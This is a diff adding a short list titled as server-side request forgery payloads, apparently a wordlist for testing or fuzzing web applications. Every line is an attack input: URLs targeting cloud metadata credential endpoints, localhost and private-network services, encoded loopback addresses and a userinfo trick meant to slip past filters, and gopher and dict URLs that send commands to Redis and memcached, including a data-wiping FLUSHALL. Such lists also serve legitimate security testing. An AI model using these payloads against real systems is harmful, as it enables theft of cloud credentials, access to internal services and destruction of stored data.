@@ -1,0 +1,17 @@
+# Server-side request forgery payloads
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://metadata.google.internal/computeMetadata/v1/
+http://127.0.0.1:6379/
+http://localhost/admin
+http://2130706433/
+http://0x7f000001/
+http://0177.0.0.1/
+http://[::1]:8080/
+http://[::ffff:127.0.0.1]/
+http://10.0.0.5/internal
+http://192.168.1.1/router
+http://trusted.example@127.0.0.1/
+gopher://127.0.0.1:6379/_FLUSHALL
+dict://localhost:11211/stats
+http://127.0.0.1.nip.io/
+http://100.100.100.200/latest/meta-data/
